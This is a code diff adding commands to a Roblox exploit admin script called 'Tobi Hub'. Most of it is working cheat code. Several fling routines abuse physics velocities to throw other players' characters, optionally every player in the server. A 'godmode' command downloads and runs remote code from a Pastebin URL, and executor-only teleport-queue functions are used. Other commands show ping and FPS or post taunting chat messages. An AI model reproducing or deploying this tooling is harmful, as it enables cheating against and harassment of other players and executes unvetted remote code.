@@ -17998,3 +17998,18003 @@ Utils.Notify(LocalPlayer, "Newest Update", format("%s - %s", _L.LatestCommit.com
 					 NormalSpin = false
 					 Mode2()		
 				 elseif C2 == "3" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode3()
+				 elseif C2 == "4" then
+					 EditingPos = true
+					 NormalSpin = true
+					 Mode4()
+				 elseif C2 == "5" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode5()
+				 elseif C2 == "6" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode6()
+				 elseif C2 == "7" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode7()
+				 elseif C2 == "8" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode8()
+				 elseif C2 == "9" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode9()
+				 elseif C2 == "10" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode10()
+				 elseif C2 == "11" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode11()
+				 elseif C2 == "12" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode12()
+				 elseif C2 == "13" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode13()
+				 elseif C2 == "14" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode14()
+				 elseif C2 == "15" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode15()
+				 elseif C2 == "16" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode16()
+				 elseif C2 == "17" then
+					 EditingPos = false
+					 NormalSpin = false
+					 Mode17()
+				 end
+	 
+			 elseif C1 == ".offset" then
+				 Offset = tonumber(C2)
+			 elseif C1 == ".speed" then
+				 Speed = tonumber(C2)
+			 elseif C1 == ".height" then
+				 Height = tonumber(C2)
+			 elseif C1 == ".power" then
+				 Power = tonumber(C2)
+			 elseif C1 == ".orbit" then
+				 if C2 == "me" then
+					 Target = Char
+				 elseif C2 == "random" then
+					 local randomPlayer = game.Players:GetPlayers()[math.random(1, #game.Players:GetPlayers())]
+					 Target = randomPlayer.Character	
+				 elseif C2 == "nearest" then
+					 local minDistance = math.huge
+					 for _, player in pairs(game.Players:GetPlayers()) do
+						 if player.Character and player.Character ~= Char then
+							 local distance = (player.Character.HumanoidRootPart.Position - Char.HumanoidRootPart.Position).magnitude
+							 if distance < minDistance then
+								 minDistance = distance
+								 Target = player.Character
+							 end
+						 end
+					 end
+				 elseif C2 == "farthest" then
+					 local maxDistance = -math.huge
+					 for _, player in pairs(game.Players:GetPlayers()) do
+						 if player.Character and player.Character ~= Char then
+							 local distance = (player.Character.HumanoidRootPart.Position - Char.HumanoidRootPart.Position).magnitude
+							 if distance > maxDistance then
+								 maxDistance = distance
+								 Target = player.Character
+							 end
+						 end
+					 end
+				 else
+					 Target = findChar(C2)
+				 end
+			 elseif C1 == ".blockhats" then
+				 for i, v in pairs(Accessories) do
+					 if v.Handle:FindFirstChild("Mesh") then
+						 v.Handle:FindFirstChild("Mesh"):Remove()
+					 else
+						 v.Handle:FindFirstChild("SpecialMesh"):Remove()
+					 end
+				 end
+			 elseif C1 == ".cmds" then
+				 for i = 1, #Commands do
+					 print(Commands[i])
+					 wait()
+				 end
+			 end
+		 end)
+	 
+		 Humanoid.Died:Connect(function()
+			 connect:Disconnect()
+		 end)
+	 
+		 Root.CFrame += Vector3.new(0, 10, 0)
+		 Root.Anchored = true
+		 for i,v in next, game:GetService("Players").LocalPlayer.Character:GetDescendants() do if v:IsA("BasePart") and v.Name ~= "HumanoidRootPart" then game:GetService("RunService").Heartbeat:connect(function() v.Velocity = Vector3.new(-30, 0, 0) v.Massless = true end) end  end
+		 wait(1)
+		 Root.Anchored = false
+ end)
+ 
+ cmd.add({"ospeed", "orbitspeed"}, {"orbitspeed <speed> (ospeed)", "Hat orbit command"}, function(...)
+		 Speed = tonumber(...)
+ end)
+ 
+ cmd.add({"omode", "orbitmode"}, {"orbitmode <1-17> (omode)", "Hat orbit command"}, function(...)
+		 Mode = tonumber(...)
+		 if (...) == "1" then
+			 EditingPos = false
+			 NormalSpin = true
+		 elseif (...) == "2" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode2()		
+		 elseif (...) == "3" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode3()
+		 elseif (...) == "4" then
+			 EditingPos = true
+			 NormalSpin = true
+			 Mode4()
+		 elseif (...) == "5" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode5()
+		 elseif (...) == "6" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode6()
+		 elseif (...) == "7" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode7()
+		 elseif (...) == "8" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode8()
+		 elseif (...) == "9" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode9()
+		 elseif (...) == "10" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode10()
+		 elseif (...) == "11" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode11()
+		 elseif (...) == "12" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode12()
+		 elseif (...) == "13" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode13()
+		 elseif (...) == "14" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode14()
+		 elseif (...) == "15" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode15()
+		 elseif (...) == "16" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode16()
+		 elseif (...) == "17" then
+			 EditingPos = false
+			 NormalSpin = false
+			 Mode17()
+		 end
+ end)
+ 
+ cmd.add({"orbitpower", "opower"}, {"orbitpower <power> (opower)", "Hat orbit command"}, function(...)
+		 Power = tonumber(...)
+ end)
+ 
+ cmd.add({"orbitheight", "oheight"}, {"orbitheight <height> (oheight)", "Hat orbit command"}, function(...)
+		 Height = tonumber(...)
+ end)
+ 
+ cmd.add({"orbitoffset", "offset"}, {"orbitoffset <height> (offset)", "Hat orbit command"}, function(...)
+		 Offset = tonumber(...)
+ end)
+ 
+ cmd.add({"godmode", "god"}, {"godmode (god)", "Makes you unable to be killed"}, function()
+	 loadstring(game:HttpGet(('https://pastebin.com/raw/bbyuynM1'),true))()
+ end)
+ 
+ cmd.add({"clickfling", "mousefling"}, {"mousefling (clickfling)", "Fling a player by clicking them"}, function()
+	 local Players = game:GetService("Players")
+	 local Mouse = game:GetService("Players").LocalPlayer:GetMouse()
+	 
+	 Mouse.Button1Down:Connect(function()
+		 local Target = Mouse.Target
+		 if Target and Target.Parent and Target.Parent:IsA("Model") and Players:GetPlayerFromCharacter(Target.Parent) then
+			 local PlayerName = Players:GetPlayerFromCharacter(Target.Parent).Name
+	 local player = game.Players.LocalPlayer
+	 local Targets = {PlayerName}
+	 
+	 local Players = game:GetService("Players")
+	 local Player = Players.LocalPlayer
+	 
+	 local AllBool = false
+	 
+	 local GetPlayer = function(Name)
+		Name = Name:lower()
+		if Name == "all" or Name == "others" then
+			AllBool = true
+			return
+		elseif Name == "random" then
+			local GetPlayers = Players:GetPlayers()
+			if table.find(GetPlayers,Player) then table.remove(GetPlayers,table.find(GetPlayers,Player)) end
+			return GetPlayers[math.random(#GetPlayers)]
+		elseif Name ~= "random" and Name ~= "all" and Name ~= "others" then
+			for _,x in next, Players:GetPlayers() do
+				if x ~= Player then
+					if x.Name:lower():match("^"..Name) then
+						return x;
+					elseif x.DisplayName:lower():match("^"..Name) then
+						return x;
+					end
+				end
+			end
+		else
+			return
+		end
+	 end
+	 
+	 local Message = function(_Title, _Text, Time)
+print(_Title)
+print(_Text)
+print(Time)
+	 end
+	 
+	 local SkidFling = function(TargetPlayer)
+		local Character = Player.Character
+		local Humanoid = Character and Character:FindFirstChildOfClass("Humanoid")
+		local RootPart = Humanoid and Humanoid.RootPart
+	 
+		local TCharacter = TargetPlayer.Character
+		local THumanoid
+		local TRootPart
+		local THead
+		local Accessory
+		local Handle
+	 
+		if TCharacter:FindFirstChildOfClass("Humanoid") then
+			THumanoid = TCharacter:FindFirstChildOfClass("Humanoid")
+		end
+		if THumanoid and THumanoid.RootPart then
+			TRootPart = THumanoid.RootPart
+		end
+		if TCharacter:FindFirstChild("Head") then
+			THead = TCharacter.Head
+		end
+		if TCharacter:FindFirstChildOfClass("Accessory") then
+			Accessory = TCharacter:FindFirstChildOfClass("Accessory")
+		end
+		if Accessoy and Accessory:FindFirstChild("Handle") then
+			Handle = Accessory.Handle
+		end
+	 
+		if Character and Humanoid and RootPart then
+			if RootPart.Velocity.Magnitude < 50 then
+				getgenv().OldPos = RootPart.CFrame
+			end
+			if THumanoid and THumanoid.Sit and not AllBool then
+			end
+			if THead then
+				workspace.CurrentCamera.CameraSubject = THead
+			elseif not THead and Handle then
+				workspace.CurrentCamera.CameraSubject = Handle
+			elseif THumanoid and TRootPart then
+				workspace.CurrentCamera.CameraSubject = THumanoid
+			end
+			if not TCharacter:FindFirstChildWhichIsA("BasePart") then
+				return
+			end
+			
+			local FPos = function(BasePart, Pos, Ang)
+				RootPart.CFrame = CFrame.new(BasePart.Position) * Pos * Ang
+				Character:SetPrimaryPartCFrame(CFrame.new(BasePart.Position) * Pos * Ang)
+				RootPart.Velocity = Vector3.new(9e7, 9e7 * 10, 9e7)
+				RootPart.RotVelocity = Vector3.new(9e8, 9e8, 9e8)
+			end
+			
+			local SFBasePart = function(BasePart)
+				local TimeToWait = 2
+				local Time = tick()
+				local Angle = 0
+	 
+				repeat
+					if RootPart and THumanoid then
+						if BasePart.Velocity.Magnitude < 50 then
+							Angle = Angle + 100
+	 
+							FPos(BasePart, CFrame.new(0, 1.5, 0) + THumanoid.MoveDirection * BasePart.Velocity.Magnitude / 1.25, CFrame.Angles(math.rad(Angle),0 ,0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, 0) + THumanoid.MoveDirection * BasePart.Velocity.Magnitude / 1.25, CFrame.Angles(math.rad(Angle), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(2.25, 1.5, -2.25) + THumanoid.MoveDirection * BasePart.Velocity.Magnitude / 1.25, CFrame.Angles(math.rad(Angle), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(-2.25, -1.5, 2.25) + THumanoid.MoveDirection * BasePart.Velocity.Magnitude / 1.25, CFrame.Angles(math.rad(Angle), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, 1.5, 0) + THumanoid.MoveDirection,CFrame.Angles(math.rad(Angle), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, 0) + THumanoid.MoveDirection,CFrame.Angles(math.rad(Angle), 0, 0))
+							task.wait()
+						else
+							FPos(BasePart, CFrame.new(0, 1.5, THumanoid.WalkSpeed), CFrame.Angles(math.rad(90), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, -THumanoid.WalkSpeed), CFrame.Angles(0, 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, 1.5, THumanoid.WalkSpeed), CFrame.Angles(math.rad(90), 0, 0))
+							task.wait()
+							
+							FPos(BasePart, CFrame.new(0, 1.5, TRootPart.Velocity.Magnitude / 1.25), CFrame.Angles(math.rad(90), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, -TRootPart.Velocity.Magnitude / 1.25), CFrame.Angles(0, 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, 1.5, TRootPart.Velocity.Magnitude / 1.25), CFrame.Angles(math.rad(90), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, 0), CFrame.Angles(math.rad(90), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, 0), CFrame.Angles(0, 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5 ,0), CFrame.Angles(math.rad(-90), 0, 0))
+							task.wait()
+	 
+							FPos(BasePart, CFrame.new(0, -1.5, 0), CFrame.Angles(0, 0, 0))
+							task.wait()
+						end
+					else
+						break
+					end
+				until BasePart.Velocity.Magnitude > 500 or BasePart.Parent ~= TargetPlayer.Character or TargetPlayer.Parent ~= Players or not TargetPlayer.Character == TCharacter or THumanoid.Sit or Humanoid.Health <= 0 or tick() > Time + TimeToWait
+			end
+			
+			workspace.FallenPartsDestroyHeight = 0/0
+			
+			local BV = Instance.new("BodyVelocity")
+			BV.Name = "EpixVel"
+			BV.Parent = RootPart
+			BV.Velocity = Vector3.new(9e8, 9e8, 9e8)
+			BV.MaxForce = Vector3.new(1/0, 1/0, 1/0)
+			
+			Humanoid:SetStateEnabled(Enum.HumanoidStateType.Seated, false)
+			
+			if TRootPart and THead then
+				if (TRootPart.CFrame.p - THead.CFrame.p).Magnitude > 5 then
+					SFBasePart(THead)
+				else
+					SFBasePart(TRootPart)
+				end
+			elseif TRootPart and not THead then
+				SFBasePart(TRootPart)
+			elseif not TRootPart and THead then
+				SFBasePart(THead)
+			elseif not TRootPart and not THead and Accessory and Handle then
+				SFBasePart(Handle)
+			else
+			end
+			
+			BV:Destroy()
+			Humanoid:SetStateEnabled(Enum.HumanoidStateType.Seated, true)
+			workspace.CurrentCamera.CameraSubject = Humanoid
+			
+			repeat
+				RootPart.CFrame = getgenv().OldPos * CFrame.new(0, .5, 0)
+				Character:SetPrimaryPartCFrame(getgenv().OldPos * CFrame.new(0, .5, 0))
+				Humanoid:ChangeState("GettingUp")
+				table.foreach(Character:GetChildren(), function(_, x)
+					if x:IsA("BasePart") then
+						x.Velocity, x.RotVelocity = Vector3.new(), Vector3.new()
+					end
+				end)
+				task.wait()
+			until (RootPart.Position - getgenv().OldPos.p).Magnitude < 25
+			workspace.FallenPartsDestroyHeight = getgenv().FPDH
+		else
+		end
+	 end
+	 
+	 getgenv().Welcome = true
+	 if Targets[1] then for _,x in next, Targets do GetPlayer(x) end else return end
+	 
+	 if AllBool then
+		for _,x in next, Players:GetPlayers() do
+			SkidFling(x)
+		end
+	 end
+	 
+	 for _,x in next, Targets do
+		if GetPlayer(x) and GetPlayer(x) ~= Player then
+			if GetPlayer(x).UserId ~= 1414978355 then
+				local TPlayer = GetPlayer(x)
+				if TPlayer then
+					SkidFling(TPlayer)
+				end
+			else
+			end
+		elseif not GetPlayer(x) and not AllBool then
+		end
+	 end
+		 end
+	 end)
+ end)
+ 
+ cmd.add({"ping"}, {"ping", "Shows your ping"}, function()
+ -- Gui to Lua
+ -- Version: 3.2
+ 
+ -- Instances:
+ 
+ local Ping = Instance.new("ScreenGui")
+ local Pingtext = Instance.new("TextLabel")
+ local UICorner = Instance.new("UICorner")
+ local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint")
+ 
+ 
+ --Properties:
+ 
+ Ping.Name = "Ping"
+ Ping.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+ Ping.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ Ping.ResetOnSpawn = false
+ 
+ Pingtext.Name = "Pingtext"
+ Pingtext.Parent = Ping
+ Pingtext.BackgroundColor3 = Color3.fromRGB(12, 4, 20)
+ Pingtext.BackgroundTransparency = 0.140
+ Pingtext.Position = UDim2.new(0, 0, 0, 48)
+ Pingtext.Size = UDim2.new(0, 201, 0, 35)
+ Pingtext.Font = Enum.Font.SourceSans
+ Pingtext.Text = "FPS:"
+ Pingtext.TextColor3 = Color3.fromRGB(255, 255, 255)
+ Pingtext.TextScaled = true
+ Pingtext.TextSize = 14.000
+ Pingtext.TextWrapped = true
+ 
+ UICorner.CornerRadius = UDim.new(1, 0)
+ UICorner.Parent = Pingtext
+ 
+ UIAspectRatioConstraint.Parent = Pingtext
+ UIAspectRatioConstraint.AspectRatio = 5.743
+ 
+ local script = Instance.new('LocalScript', Pingtext)
+ local RunService = game:GetService("RunService")
+ RunService.RenderStepped:Connect(function(ping) 
+ script.Parent.Text = ("Ping: " ..game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValueString(math.round(2/ping))) -- your ping
+ end)
+		 end)
+ 
+		 cmd.add({"fps"}, {"fps", "Shows your fps"}, function()
+ -- Gui to Lua
+ -- Version: 3.2
+ 
+ -- Instances:
+ 
+ local Fps = Instance.new("ScreenGui")
+ local Fpstext = Instance.new("TextLabel")
+ local UICorner = Instance.new("UICorner")
+ local UIAspectRatioConstraint = Instance.new("UIAspectRatioConstraint")
+ 
+ 
+ --Properties:
+ 
+ Fps.Name = "Fps"
+ Fps.Parent = game.Players.LocalPlayer:WaitForChild("PlayerGui")
+ Fps.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+ Fps.ResetOnSpawn = false
+ 
+ Fpstext.Name = "Fpstext"
+ Fpstext.Parent = Fps
+ Fpstext.BackgroundColor3 = Color3.fromRGB(12, 4, 20)
+ Fpstext.BackgroundTransparency = 0.140
+ Fpstext.Position = UDim2.new(0, 0, 0, 6)
+ Fpstext.Size = UDim2.new(0, 201, 0, 35)
+ Fpstext.Font = Enum.Font.SourceSans
+ Fpstext.Text = "FPS:"
+ Fpstext.TextColor3 = Color3.fromRGB(255, 255, 255)
+ Fpstext.TextScaled = true
+ Fpstext.TextSize = 14.000
+ Fpstext.TextWrapped = true
+ 
+ UICorner.CornerRadius = UDim.new(1, 0)
+ UICorner.Parent = Fpstext
+ 
+ UIAspectRatioConstraint.Parent = Fpstext
+ UIAspectRatioConstraint.AspectRatio = 5.743
+ 
+ local script = Instance.new('LocalScript', Fpstext)
+ local RunService = game:GetService("RunService")
+ RunService.RenderStepped:Connect(function(frame) 
+ script.Parent.Text = ("FPS: "..math.round(1/frame)) 
+ end)
+		 end)
+ 
+ cmd.add({"commands", "cmds"}, {"commands (cmds)", "Open the command list"}, function()
+	 gui.commands()
+ end)
+ 
+ cmd.add({"commandcount", "cc"}, {"commandcount (cc)", "Counds how many commands NA has"}, function()
+ 
+ Notify({
+	 Description = "Tobi Hub currently has ".. commandcount .. " commands";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+	 });
+ end)
+ 
+ hiddenfling = false
+ cmd.add({"walkfling", "wfling"}, {"walkfling (wfling) [THANKS TO X]", "probably the best fling lol"}, function()
+	 Notify({
+		 Description = "Walkfling enabled";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+		 
+		 });
+	 if game:GetService("ReplicatedStorage"):FindFirstChild("juisdfj0i32i0eidsuf0iok") then
+		 hiddenfling = true
+	 else
+		 hiddenfling = true
+		 detection = Instance.new("Decal")
+		 detection.Name = "juisdfj0i32i0eidsuf0iok"
+		 detection.Parent = game:GetService("ReplicatedStorage")
+		 local function fling()
+			 local hrp, c, vel, movel = nil, nil, nil, 0.1
+			 while true do
+				 game:GetService("RunService").Heartbeat:Wait()
+				 if hiddenfling then
+					 local lp = game.Players.LocalPlayer
+					 while hiddenfling and not (c and c.Parent and hrp and hrp.Parent) do
+						 game:GetService("RunService").Heartbeat:Wait()
+						 c = lp.Character
+						 hrp = c:FindFirstChild("HumanoidRootPart") or c:FindFirstChild("Torso") or c:FindFirstChild("UpperTorso")
+					 end
+					 if hiddenfling then
+						 vel = hrp.Velocity
+						 hrp.Velocity = vel * 10000 + Vector3.new(0, 10000, 0)
+						 game:GetService("RunService").RenderStepped:Wait()
+						 if c and c.Parent and hrp and hrp.Parent then
+							 hrp.Velocity = vel
+						 end
+						 game:GetService("RunService").Stepped:Wait()
+						 if c and c.Parent and hrp and hrp.Parent then
+							 hrp.Velocity = vel + Vector3.new(0, movel, 0)
+							 movel = movel * -1
+						 end
+					 end
+				 end
+			 end
+		 end
+		 
+		 fling()
+	 end
+ end)
+ 
+ cmd.add({"unwalkfling", "unwfling"}, {"unwalkfling (unwfling)", "stop the walkfling command"}, function()
+	 Notify({
+		 Description = "Walkfling disabled";
+		 Title = "Tobi Hub";
+		 Duration = 5;
+		 
+		 });
+		 hiddenfling = false
+ end)
+ 
+ cmd.add({"fling3"}, {"fling3 <player>", "another variant of fling"}, function(...)
+	 oldcframe = Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+	 
+ User = (...)
+ Target = getPlr(User)
+	 
+			 hiddenfling = true
+			 
+ if game:GetService("ReplicatedStorage"):FindFirstChild("juisdfj0i32i0eidsuf0iok") then
+		 hiddenfling = true
+	 else
+		 detection = Instance.new("Decal")
+		 detection.Name = "juisdfj0i32i0eidsuf0iok"
+		 detection.Parent = game:GetService("ReplicatedStorage")
+		 local function fling()
+			 local hrp, c, vel, movel = nil, nil, nil, 0.1
+			 while true do
+				 game:GetService("RunService").Heartbeat:Wait()
+				 if hiddenfling then
+					 local lp = game.Players.LocalPlayer
+					 while hiddenfling and not (c and c.Parent and hrp and hrp.Parent) do
+						 game:GetService("RunService").Heartbeat:Wait()
+						 c = lp.Character
+						 hrp = c:FindFirstChild("HumanoidRootPart") or c:FindFirstChild("Torso") or c:FindFirstChild("UpperTorso")
+					 end
+					 if hiddenfling then
+						 vel = hrp.Velocity
+						 hrp.Velocity = vel * 10000 + Vector3.new(0, 10000, 0)
+						 game:GetService("RunService").RenderStepped:Wait()
+						 if c and c.Parent and hrp and hrp.Parent then
+							 hrp.Velocity = vel
+						 end
+						 game:GetService("RunService").Stepped:Wait()
+						 if c and c.Parent and hrp and hrp.Parent then
+							 hrp.Velocity = vel + Vector3.new(0, movel, 0)
+							 movel = movel * -1
+						 end
+					 end
+				 end
+			 end
+		 end
+		 fling()
+			 end
+			 Player.Character.Humanoid:SetStateEnabled("Seated", false)
+			 Player.Character.Humanoid.Sit = true
+			 if User == "all" or User == "others" then
+				 for _,x in next, game.Players:GetPlayers() do
+					 for i=1, 10 do
+						 wait(0.017)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, 4)
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -2)
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -3)
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, 2)
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -1)
+						 wait(0.01)
+						 game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame = x.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -1)
+						 end
+					 end
+			 else
+		 for i=1, 10 do
+		 wait(0.017)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, 4)
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -2)
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -3)
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, 2)
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -1)
+		 wait(0.01)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = Target.Character.HumanoidRootPart.CFrame * CFrame.new(0, 0, -1)
+		 end
+		 end
+		 sFLY(true)
+		 speedofthevfly = 1
+		 wait(0.3)
+		 Players.LocalPlayer.Character.HumanoidRootPart.CFrame = oldcframe
+		 wait(0.13)
+				 Player.Character.Humanoid:SetStateEnabled("Seated", true)
+					 Player.Character.Humanoid.Sit = false
+		 FLYING = false
+			 game.Players.LocalPlayer.Character.Humanoid.PlatformStand = false
+			 hiddenfling = false
+ end)
+ 
+ cmd.add({"rjre", "rejoinrefresh"}, {"rjre (rejoinrefresh)", "Rejoins and teleports you to the position where you were before"}, function()
+ 
+	 queueteleport = (syn and syn.queue_on_teleport) or queue_on_teleport or (fluxus and fluxus.queue_on_teleport)
+ 
+	 
+	 if not DONE then
+	   DONE = true
+	   local qot = print("a")
+	   local hrp = game.Players.LocalPlayer.Character and game.Players.LocalPlayer.Character:FindFirstChild("HumanoidRootPart")
+	   if hrp then
+		 qot = "task.spawn(function() end) repeat wait() until game and game:IsLoaded() local lp = game:GetService('Players').LocalPlayer local char = lp.Character or lp.CharacterAdded:Wait() repeat char:WaitForChild('HumanoidRootPart').CFrame = CFrame.new("..tostring(hrp.CFrame)..") wait() until (Vector3.new("..tostring(hrp.Position)..") - char:WaitForChild('HumanoidRootPart').Position).Magnitude < 10"
+	   end
+	   queueteleport(qot)
+	   game:GetService("TeleportService"):TeleportCancel()
+		 game:GetService("TeleportService"):TeleportToPlaceInstance(game.PlaceId, game.JobId, game.Players.LocalPlayer)
+	 end
+		 end)
+ 
+ cmd.add({"rejoin", "rj"}, {"rejoin (rj)", "Rejoin the game"}, function()
+	 game:GetService("TeleportService"):Teleport(game.PlaceId)
+	 wait()
+	 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Rejoining...";
+ Title = "Tobi Hub";
+ Duration = 5;
+ 
+ });
+ end)
+ 
+ wrap(function()
+	 --i am so not putting an emulator as a command here
+ end)
+ 
+ --[ LOCALPLAYER ]--
+ local function respawn()
+ cf = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+ game.Players.LocalPlayer.Character.Humanoid.Health = 0
+ player.CharacterAdded:wait(1); wait(0.2);
+	 character:WaitForChild("HumanoidRootPart").CFrame = cf
+	 end
+ 
+ local function refresh()
+ cf = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+ game.Players.LocalPlayer.Character.Humanoid.Health = 0
+ player.CharacterAdded:wait(1); wait(0.2);
+	 character:WaitForChild("HumanoidRootPart").CFrame = cf
+ end
+ 
+ local abort = 0
+ local function getTools(amt)
+	 if not amt then amt = 1 end
+	 local toolAmount, grabbed = 0, {}
+	 local lastCF = character.PrimaryPart.CFrame
+	 local ab = abort
+	 
+	 for i, v in pairs(localPlayer:FindFirstChildWhichIsA("Backpack"):GetChildren()) do
+		 if v:IsA("BackpackItem") then
+			 toolAmount = toolAmount + 1
+		 end
+	 end
+	 if toolAmount >= amt then return localPlayer:FindFirstChildWhichIsA("Backpack"):GetChildren() end
+	 if not localPlayer:FindFirstChildWhichIsA("Backpack"):FindFirstChildWhichIsA("BackpackItem") then return end
+	 
+	 repeat
+		 repeat wait() until localPlayer:FindFirstChildWhichIsA("Backpack") or ab ~= abort
+		 backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+		 wrap(function()
+			 repeat wait() until backpack:FindFirstChildWhichIsA("BackpackItem")
+			 for _, tool in pairs(backpack:GetChildren()) do
+				 if #grabbed >= amt or ab ~= abort then break end
+				 if tool:IsA("BackpackItem") then
+					 tool.Parent = localPlayer
+					 table.insert(grabbed, tool)
+				 end
+			 end
+		 end)
+		 
+		 respawn()
+		 wait(.1)
+	 until
+		 #grabbed >= amt or ab ~= abort
+	 
+	 repeat wait() until localPlayer.Character and tostring(localPlayer.Character) ~= "respawn_" and localPlayer.Character == character
+	 wait(.2)
+	 
+	 repeat wait() until localPlayer:FindFirstChildWhichIsA("Backpack") or ab ~= abort
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 for _, tool in pairs(grabbed) do
+		 if tool:IsA("BackpackItem") then
+			 tool.Parent = backpack
+		 end
+	 end
+	 wrap(function()
+		 repeat wait() until character.PrimaryPart
+		 wait(.2)
+		 character:SetPrimaryPartCFrame(lastCF)
+	 end)
+	 wait(.2)
+	 return grabbed
+ end
+ 
+ cmd.add({"joke"}, {"joke", "Random joke generator"}, function()
+   coroutine.wrap(function()
+		 local HttpService = game:GetService('HttpService')
+		 local check = "https://official-joke-api.appspot.com/jokes/programming/random"
+		 local final1 = game:HttpGet(check)
+		 local final = string.gsub(final1, "[%[%]]", "")
+		 local decoded = HttpService:JSONDecode(final)
+		 
+			  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(decoded.setup, 'All')
+		 wait(2)
+			  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(decoded.punchline, 'All')
+   end)()
+ 
+ end)
+ cmd.add({"idiot"}, {"idiot <player>", "Tell someone that they are an idiot"}, function(...)
+			 local old = getChar().HumanoidRootPart.CFrame
+ 
+ Username = (...)
+ 
+	 Players = game:GetService("Players")
+		 HRP = game.Players.LocalPlayer.Character.HumanoidRootPart.Anchored
+		 
+ 
+ target = getPlr(Username)
+ 
+	 getChar().HumanoidRootPart.CFrame = target.Character.Humanoid.RootPart.CFrame * CFrame.new(0, 1, 4)
+ local message = "Hey " .. target.Name .. ""
+  game.ReplicatedStorage.DefaultChatSystemChatEvents.SayMessageRequest:FireServer(message, 'All')
+ wait(1)
